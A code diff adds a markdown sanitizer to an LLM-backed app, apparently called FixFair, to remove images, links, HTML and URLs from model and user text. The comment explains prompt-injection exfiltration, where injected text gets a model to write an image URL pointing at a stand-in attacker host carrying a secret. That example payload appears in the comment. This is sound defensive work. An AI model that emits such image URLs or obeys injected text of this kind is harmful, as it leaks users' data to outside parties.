@@ -74,6 +74,31 @@ def wrap_untrusted(tag: str, text: str) -> str:
     return f"<{tag}>\n{safe}\n</{tag}>"
 
 
+# ---- 2b. Output sanitizer: no links or images from model or user text ----------------------------
+# Model output and user-written text are rendered as markdown. A markdown image loads its URL as soon as the page
+# renders, so injected text that gets a model to write ![](https://attacker.site/?d=SECRET) would send data to that
+# site with no click (the classic LLM-app exfiltration path); a link can phish ("[Pay the deposit here](...)").
+# FixFair never needs a link or image in model or user text, so they are removed rather than filtered by domain.
+_MD_IMAGE = re.compile(r"!\[[^\]]*\]\s*\([^)]*\)")
+_MD_LINK = re.compile(r"\[([^\]]+)\]\s*\(([^)]*)\)")
+_MD_REF_DEF = re.compile(r"^\s*\[[^\]]+\]:\s*\S+.*$", re.M)   # without it, [text][ref] is plain text
+_AUTOLINK = re.compile(r"<\s*(?:https?|ftp|mailto|data|javascript):[^>]*>", re.I)
+_HTML_TAG = re.compile(r"</?\s*[a-zA-Z][^>]*>")
+_URL = re.compile(r"(?:https?|ftp|data|javascript):[^\s)\]>]+|www\.[^\s)\]>]+", re.I)
+
+
+def sanitize_markdown(text: str) -> tuple[str, int]:
+    """Remove images, links, link definitions, HTML tags and bare URLs. Returns (clean text, how many removed).
+    Link text is kept ("[pay here](url)" -> "pay here"); images and URLs become a visible placeholder."""
+    t = str(text or "")
+    n = 0
+    for pat, repl in ((_MD_IMAGE, "[image removed]"), (_MD_REF_DEF, ""), (_MD_LINK, r"\1"),
+                      (_AUTOLINK, "[link removed]"), (_HTML_TAG, ""), (_URL, "[link removed]")):
+        t, k = pat.subn(repl, t)
+        n += k
+    return t, n
+
+
 # ---- 3. False claims for the review queue -----------------------------------------------------
 def false_license_claim(bio: str, licensed_roc: bool) -> bool:
     claims = re.search(r"\blicensed\b(?! contractor;?)(?!.{0,20}\bnot\b)", bio, re.I) and not re.search(
